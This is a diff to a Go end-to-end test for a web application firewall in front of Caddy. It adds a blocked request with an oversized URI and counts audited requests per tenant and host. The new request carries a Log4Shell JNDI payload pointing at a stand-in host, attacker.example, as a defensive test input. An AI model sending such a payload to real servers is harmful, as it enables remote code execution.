@@ -12,6 +12,7 @@ import (
 	"context"
 	"errors"
 	"fmt"
+	"maps"
 	"net/http"
 	"os"
 	"os/exec"
@@ -144,11 +145,16 @@ func TestWAFRealCaddy_Audit(t *testing.T) {
 		t.Fatalf("sync: %v", err)
 	}
 
+	// A URI past journald's 48 KiB line limit, in two-byte characters so that a
+	// cut can fall inside one: it must still be recorded.
+	longURI := []string{"GET /?q=" + strings.Repeat("é", 30<<10) + " HTTP/1.1\r\nHost: " + aliceHost +
+		"\r\nUser-Agent: waf-e2e\r\nAccept: */*\r\nX-Api-Version: ${jndi:ldap://attacker.example/a}\r\nConnection: close\r\n\r\n"}
+	c.Expect(t, hits, "alice, BLOCK with a long URI", aliceHost, longURI, http.StatusForbidden, false)
 	c.Expect(t, hits, "alice, BLOCK", aliceHost, caddytest.Log4Shell(t, aliceHost), http.StatusForbidden, false)
 	c.Expect(t, hits, "bob, DETECT", bobHost, caddytest.Log4Shell(t, bobHost), http.StatusOK, true)
 	c.Expect(t, hits, "bob, harmless", bobHost, caddytest.Request(bobHost, "GET", "", ""), http.StatusOK, true)
 
-	// check collects through read and expects exactly the block and the
+	// check collects through read and expects exactly the two blocks and the
 	// detection.
 	check := func(t *testing.T, read func(string, time.Time) (waflog.Batch, error)) {
 		t.Helper()
@@ -158,30 +164,35 @@ func TestWAFRealCaddy_Audit(t *testing.T) {
 			return nil
 		}, nil)
 		collector.since = time.Now().Add(-time.Minute)
-		for deadline := time.Now().Add(20 * time.Second); len(audited) < 2 && time.Now().Before(deadline); time.Sleep(200 * time.Millisecond) {
+		requests := func() (n int) {
+			for _, e := range audited {
+				n += wafDetail(t, e).Requests
+			}
+			return n
+		}
+		for deadline := time.Now().Add(20 * time.Second); requests() < 3 && time.Now().Before(deadline); time.Sleep(200 * time.Millisecond) {
 			collector.poll(context.Background())
 		}
 		// Another poll finds nothing new.
 		collector.poll(context.Background())
-		got := map[string]wafMatchDetail{}
+		got := map[string]int{} // requests, by action, tenant and host
 		for _, e := range audited {
 			t.Logf("audit: %s tenant %q %s", e.Action, e.ResourceID, e.Detail)
 			if strings.Contains(e.Detail, "jndi") || strings.Contains(e.Detail, "attacker") {
 				t.Errorf("the entry carries request data: %s", e.Detail)
 			}
-			got[e.Action+" "+e.ResourceID] = wafDetail(t, e)
-		}
-		if len(audited) != 2 {
-			t.Fatalf("entries = %d, want one block and one detection", len(audited))
-		}
-		for key, host := range map[string]string{
-			"network_policy.waf_block alice": aliceHost,
-			"network_policy.waf_detect bob":  bobHost,
-		} {
-			d, ok := got[key]
-			if !ok || d.Host != host || d.Requests != 1 || !slices.Contains(d.RuleIDs, 944150) {
-				t.Errorf("%s = %+v (present %v), want host %s, 1 request, rule 944150", key, d, ok, host)
+			d := wafDetail(t, e)
+			if !slices.Contains(d.RuleIDs, 944150) {
+				t.Errorf("no rule 944150 in %s", e.Detail)
 			}
+			got[e.Action+" "+e.ResourceID+" "+d.Host] += d.Requests
+		}
+		want := map[string]int{
+			"network_policy.waf_block alice " + aliceHost: 2,
+			"network_policy.waf_detect bob " + bobHost:    1,
+		}
+		if !maps.Equal(got, want) {
+			t.Errorf("requests = %v, want %v", got, want)
 		}
 	}
 
